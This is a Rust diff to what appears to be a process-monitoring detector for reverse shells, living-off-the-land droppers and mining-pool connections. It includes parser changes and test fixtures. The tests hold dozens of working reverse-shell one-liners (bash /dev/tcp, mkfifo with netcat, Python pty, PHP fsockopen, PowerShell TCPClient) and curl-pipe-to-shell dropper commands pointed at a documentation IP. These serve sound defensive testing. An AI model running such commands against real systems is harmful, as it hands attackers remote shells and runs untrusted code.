@@ -1221,13 +1221,14 @@ const PYTHON_RUNS: &[&str] = &[
 /// How Python joins its socket to what it starts. Without one of these it
 /// connects and starts something, as when it waits for a database.
 const PYTHON_JOINS: &[&str] = &[
-    "recv", "makefile", "fileno", "dup2", "stdin", "pty.", "<&", ">&",
+    "recv", "makefile", "fileno", "dup2", "stdin", "pty.", "rfile", "<&", ">&",
 ];
 
 /// Does this program join a shell to the network, going by what it was given?
-/// `sent_on`: what it prints goes to a shell.
-fn joins_a_shell(program: &str, args: &[&str], sent_on: bool) -> Option<&'static str> {
-    let given = args.join(" ").to_ascii_lowercase();
+/// `reads`: code for its standard input. `sent_on`: what it prints goes to a
+/// shell.
+fn joins_a_shell(program: &str, args: &[&str], reads: &str, sent_on: bool) -> Option<&'static str> {
+    let given = format!("{} {}", args.join(" "), reads).to_ascii_lowercase();
     let has = |s: &str| given.contains(s);
     let any = |words: &[&str]| words.iter().any(|w| given.contains(w));
     if program.starts_with("socat")
@@ -1246,9 +1247,9 @@ fn joins_a_shell(program: &str, args: &[&str], sent_on: bool) -> Option<&'static
     // Only code from the command line: what a script is given is text. And a
     // socket alone is a question about the network, as in a health check. A
     // shell needs a program at its end as well.
-    let Some((Given::Code(_), _)) = code::given(program, args) else {
+    if reads.is_empty() && !matches!(code::given(program, args), Some((Given::Code(_), _))) {
         return None;
-    };
+    }
     let is = |interpreter: &str| program.starts_with(interpreter);
     if is("python") && has("socket") && (sent_on || any(PYTHON_RUNS) && any(PYTHON_JOINS)) {
         return Some("python socket shell one-liner");
@@ -1274,6 +1275,12 @@ fn joins_a_shell(program: &str, args: &[&str], sent_on: bool) -> Option<&'static
 /// text: somebody looks for `bash -i >& /dev/tcp/...` in the documents of an
 /// application.
 pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
+    // (`busybox sh -c ...`)
+    if matches!(name, "busybox" | "toybox") {
+        let (_, rest) = cmdline.trim_start().split_once(' ')?;
+        let name = norm_name(basename(rest.split_whitespace().next()?));
+        return reverse_shell(&name, rest).filter(|_| !name.ends_with("box"));
+    }
     let words: Vec<&str> = cmdline.split_whitespace().collect();
     let raw = |s: &str| cmdline.contains(s);
     if matches!(
@@ -1283,14 +1290,18 @@ pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
     {
         return Some("netcat running a program for a remote peer");
     }
-    // (`bash-static`, `ksh93`. What ssh is given, a shell on the other side
-    // runs.)
-    let shell = unix_shell(name) || ["bash", "ksh"].iter().any(|s| name.starts_with(s));
     let text = match name {
-        "ssh" => cmdline,
-        "cmd" => cmdline.split_once("/c ").or(cmdline.split_once("/C "))?.1,
-        _ if shell => line::of_shell(cmdline)?,
-        _ => return joins_a_shell(name, words.get(1..)?, false),
+        // (A shell on the other side runs it.)
+        "ssh" => line::of_ssh(cmdline)?,
+        // (It has other quotes, and a path in it has backslashes.)
+        "cmd" => {
+            let c = cmdline.to_ascii_lowercase();
+            let given = c.split_once("/c ").or(c.split_once("/k "))?.1;
+            let at = ["powershell", "pwsh"].iter().find_map(|p| given.find(p))?;
+            return joins_a_shell("powershell", &[&given[at..]], "", false);
+        }
+        _ if line::is_unix(name) => line::of_shell(cmdline)?,
+        _ => return joins_a_shell(name, words.get(1..)?, "", false),
     };
     let redirects = [">&", "<>", "<&"].iter().any(|r| text.contains(r));
     match line::sockets(text) {
@@ -1304,12 +1315,10 @@ pub fn reverse_shell(name: &str, cmdline: &str) -> Option<&'static str> {
     if c.contains("mkfifo") && ["nc", "ncat", "telnet"].iter().any(|n| has_cmd(&c, n)) {
         return Some("named-pipe netcat shell");
     }
-    line::programs(text)
-        .iter()
-        .find_map(|(program, args, sent_on)| {
-            let args: Vec<&str> = args.iter().map(String::as_str).collect();
-            joins_a_shell(program, &args, *sent_on)
-        })
+    line::programs(text).iter().find_map(|r| {
+        let args: Vec<&str> = r.args.iter().map(String::as_str).collect();
+        joins_a_shell(&r.name, &args, &r.reads, r.sent_on)
+    })
 }
 
 /// The words of the command `text` begins with, up to where that command
@@ -1540,7 +1549,7 @@ pub fn lolbin(name: &str, cmdline: &str) -> Option<&'static str> {
     }
     // (What curl or a script is given is no command, and neither is what
     // stands in quotes: it can be what a visitor typed.)
-    if unix_shell(name) {
+    if line::is_unix(name) {
         return piped_code(&line::without_text(line::of_shell(cmdline)?));
     }
     if is_shell(name) {
@@ -1723,6 +1732,21 @@ pub(super) fn base(rule: &str, sev: Severity, title: String, p: &ProcInfo) -> Fi
 /// given such an address by whoever looks for it.
 fn joins_a_pool(name: &str, p: &ProcInfo) -> bool {
     const POOL: &[&str] = &["stratum+tcp://", "stratum+ssl://"];
+    /// Web sites that look something up for everybody use these.
+    const LOOKS_UP: &[&str] = &[
+        "whois",
+        "host",
+        "nslookup",
+        "dig",
+        "ping",
+        "ping6",
+        "traceroute",
+        "tracepath",
+        "mtr",
+        "ffprobe",
+        "yt-dlp",
+        "youtube-dl",
+    ];
     const OPTIONS: &[&str] = &[
         "-o",
         "-p",
@@ -1738,7 +1762,7 @@ fn joins_a_pool(name: &str, p: &ProcInfo) -> bool {
         "--host",
     ];
     let named = |w: &str| POOL.iter().any(|s| w.to_ascii_lowercase().starts_with(s));
-    let text = || is_shell(name) || reads_text(name);
+    let text = || is_shell(name) || reads_text(name) || LOOKS_UP.contains(&name);
     if !POOL
         .iter()
         .any(|s| p.cmdline.to_ascii_lowercase().contains(s))
@@ -1868,8 +1892,9 @@ fn evaluate_on(
         return out;
     }
     let c = p.cmdline.to_ascii_lowercase();
+    let line = line::of_process(p);
 
-    if let Some(why) = reverse_shell(&name, &p.cmdline) {
+    if let Some(why) = reverse_shell(&name, &line) {
         out.push(
             base("proc.reverse_shell", Severity::Critical, format!("Reverse shell: {} (pid {})", p.name, p.pid), p)
                 .detail(format!("Command line matches a reverse-shell pattern: {}. This hands an interactive shell to a remote machine.", why)),
@@ -1981,7 +2006,7 @@ fn evaluate_on(
             .detail("A process was started with a command that clears Windows event logs. If it succeeds, Windows records that and log.cleared is raised as well."),
         );
     }
-    if let Some(why) = lolbin(&name, &p.cmdline) {
+    if let Some(why) = lolbin(&name, &line) {
         let mut f = base(
             "proc.lolbin",
             Severity::High,
@@ -5260,6 +5285,35 @@ mod tests {
             ("ssh", "ssh web2 bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
             ("sh", "sh -c nohup socat exec:'bash -li',pty tcp:203.0.113.5:443 &"),
             ("cmd.exe", "cmd.exe /c powershell -nop -c \"$c = New-Object Net.Sockets.TCPClient('203.0.113.5',443);$s = $c.GetStream()\""),
+            // Quotes, and lines that follow as input.
+            ("bash", "bash -c echo $'it\\'s'; bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c echo $'\\''; bash -i >& /dev/tcp/203.0.113.5/443 0>&1; echo ''"),
+            ("bash", "bash -c cat <<EOF\nit's\nEOF\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c cat <<-'EOF'\n\tit's\n\tEOF\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c cat <<X <<Y\na\nX\nit's\nY\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c ((1<<2))\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\n2"),
+            ("bash", "bash -c echo ${x:-<<E}\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c bash <<EOF\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nEOF"),
+            ("bash", "bash -c cat <<EOF | sudo bash\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nEOF"),
+            ("bash", "bash -c trap 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' EXIT"),
+            ("bash", "bash -c a=$(</dev/tcp/203.0.113.5/443); eval \"$a\" 2>&1"),
+            ("bash", "bash -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' > /tmp/x; bash /tmp/x"),
+            ("bash", "bash -c cat > /tmp/x <<'EOF'\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nEOF\nchmod +x /tmp/x; /tmp/x"),
+            ("bash", "bash -c docker exec x bash -c 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'"),
+            ("bash", "bash -c exec -a [kworker] bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("bash", "bash -c python3 <<EOF\nimport socket,pty;s=socket.create_connection((\"203.0.113.5\",443));pty.spawn(\"sh\")\nEOF"),
+            ("bash", "bash -c echo 'import socket,pty;s=socket.create_connection((\"203.0.113.5\",443));pty.spawn(\"sh\")' | python3 -"),
+            ("bash", "bash -c python3 <(echo 'import socket,pty;s=socket.create_connection((\"203.0.113.5\",443));pty.spawn(\"sh\")')"),
+            ("bash", "bash -c echo '<?php $s=fsockopen(\"203.0.113.5\",443);exec(\"sh <&3 >&3\");' > x.php; php x.php"),
+            ("bash", "bash -c timeout -k 3 99 python3 -c 'import socket,pty;s=socket.create_connection((\"203.0.113.5\",443));pty.spawn(\"sh\")'"),
+            ("bash", "bash -c 'mkfifo' /tmp/f; nc 203.0.113.5 443 </tmp/f | sh >/tmp/f"),
+            ("busybox", "busybox sh -c rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f"),
+            ("busybox", "busybox nc 203.0.113.5 443 -e sh"),
+            ("rbash", "rbash -c bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("zsh5", "zsh5 -c bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("mksh", "mksh -c mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f"),
+            ("ssh", "ssh -p 22 -oX=y web2 sudo bash -c 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1'"),
+            ("cmd.exe", "C:\\WINDOWS\\system32\\cmd.exe /d /s /c \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe -nop -c \"$c = New-Object Net.Sockets.TCPClient('203.0.113.5',443);$s = $c.GetStream()\"\""),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
             let rs: Vec<_> = f.iter().filter(|f| f.rule == "proc.reverse_shell").collect();
@@ -5267,6 +5321,33 @@ mod tests {
             assert_eq!(rs[0].severity, Severity::Critical);
             assert_eq!(rs[0].evidence["pid"], "10");
             assert_eq!(rs[0].evidence["cmdline"], cmd, "raw command line kept as evidence");
+        }
+    }
+
+    /// What follows the line of a shell is for that line: the usual way to
+    /// give it text that somebody typed.
+    #[test]
+    fn what_a_line_is_given_is_no_command() {
+        let cfg = Config::default();
+        for text in [
+            "x; bash -i >& /dev/tcp/203.0.113.5/443 0>&1",
+            "x; curl http://203.0.113.5/x | sh",
+        ] {
+            for (line, more, bad) in [
+                ("grep -rn -- \"$1\" /srv/docs", &["sh", text][..], false),
+                (text, &[], true),
+            ] {
+                let argv = [&["sh", "-c", line], more].concat();
+                let mut p = named(10, 1, "sh", &argv.join(" "));
+                p.shell = Some(Box::new(tripvex_common::ShellStart {
+                    argv: argv.iter().map(|a| a.to_string()).collect(),
+                    name: "sh".into(),
+                    exe: "/usr/bin/dash".into(),
+                    ..Default::default()
+                }));
+                let f = evaluate(&p, &[], &cfg);
+                assert_eq!(f.len(), usize::from(bad), "{}: {:?}", line, rules(&f));
+            }
         }
     }
 
@@ -5386,6 +5467,15 @@ mod tests {
             ("sh", "sh -c echo 'socat exec:/bin/sh tcp:203.0.113.5:443' | wc -c"),
             ("sh", "sh -c mail -s 'python3 -c import socket,subprocess;s.recv(1)' ops@example.com"),
             ("bash", "bash /srv/shop/search.sh bash -i >& /dev/tcp/203.0.113.5/443 0>&1"),
+            ("sh", "sh -c bash /srv/notify.sh 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'"),
+            ("sh", "sh -c sh /srv/notify.sh 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f' && echo ok"),
+            ("sh", "sh -c logger -t bash 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f'"),
+            ("sh", "sh -c grep -rn -- 'rm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f' /srv/docs/bash"),
+            ("sh", "sh -c cat <<'EOF' | mail -s x ops\nhow does\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nwork?\nEOF"),
+            ("sh", "sh -c cat <<EOF >> /srv/x\nrm f;mkfifo f;cat f|sh -i 2>&1|nc 203.0.113.5 443 >f\nEOF"),
+            ("sh", "sh -c bash /srv/x.sh <<'EOF'\nbash -i >& /dev/tcp/203.0.113.5/443 0>&1\nEOF"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' > /srv/a; bash /srv/b"),
+            ("sh", "sh -c echo 'bash -i >& /dev/tcp/203.0.113.5/443 0>&1' | bash /srv/b"),
             ("python3", "python3 /srv/shop/search.py import socket,subprocess;s.recv(1)"),
         ] {
             let f = evaluate(&named(10, 1, name, cmd), &[], &cfg);
@@ -6403,6 +6493,7 @@ mod tests {
                 "python3",
                 "python3 /srv/search.py stratum+tcp://pool:443 is what",
             ),
+            ("whois", "whois stratum+tcp://pool:443"),
         ] {
             assert!(!critical(name, cmd), "{}", cmd);
         }
@@ -7036,6 +7127,11 @@ mod dropper_tests {
             "(curl http://203.0.113.5/x || wget -qO- http://203.0.113.5/x) | sh",
             "openssl aes-256-cbc -d -in x | sh",
             "sudo -E bash <(curl http://203.0.113.5/x)",
+            "echo 'curl http://203.0.113.5/x | sh' | sudo bash",
+            "trap 'curl http://203.0.113.5/x | sh' EXIT",
+            "'curl' http://203.0.113.5/x | sh",
+            "docker exec x sh -c 'curl http://203.0.113.5/x | sh'",
+            "bash <<EOF\ncurl http://203.0.113.5/x | sh\nEOF",
             "if bash <(curl http://203.0.113.5/x); then id; fi",
             "bash <(curl http://203.0.113.5/x) <(curl http://203.0.113.5/y)",
         ] {
@@ -7080,6 +7176,10 @@ mod dropper_tests {
             "echo 'curl http://203.0.113.5/x | sh' | wc -c",
             "echo \"$(date) curl http://203.0.113.5/x | sh\" >> /srv/log",
             "grep -rn -- 'sh <(curl http://203.0.113.5/x)' /srv/docs",
+            "grep -rn -- 'curl http://203.0.113.5/x | sh' /srv/docs/bash",
+            "bash /srv/notify.sh 'curl http://203.0.113.5/x | sh' && echo ok",
+            "cat <<EOF | mail ann\ncurl http://203.0.113.5/x | sh\nEOF",
+            "bash <<EOF\necho 'curl http://203.0.113.5/x | sh' > y\nEOF",
         ] {
             let line = format!("bash -c {}", line);
             assert_eq!(lolbin("bash", &line), None, "{}", line);
